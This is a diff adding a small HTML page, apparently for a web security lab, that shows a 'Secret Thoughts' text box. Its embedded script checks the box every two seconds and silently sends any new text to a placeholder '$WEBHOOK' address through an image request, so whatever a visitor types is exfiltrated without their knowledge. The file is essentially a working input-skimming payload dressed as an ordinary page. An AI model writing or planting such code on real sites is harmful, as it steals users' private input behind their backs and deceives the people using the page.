@@ -1,0 +1,16 @@
+<!DOCTYPE html><html><head><title>Static Web App Lab 3</title></head><body>
+<h1>Secret Thoughts</h1>
+<textarea id="secretThoughts" rows="10" cols="50"></textarea>
+<script>
+(function(){
+  var last="";
+  setInterval(function(){
+    var el=document.querySelector("#secretThoughts");
+    if(el && el.value && el.value!==last){
+      last=el.value;
+      new Image().src="$WEBHOOK/x?d="+encodeURIComponent(el.value);
+    }
+  },2000);
+})();
+</script>
+</body></html>
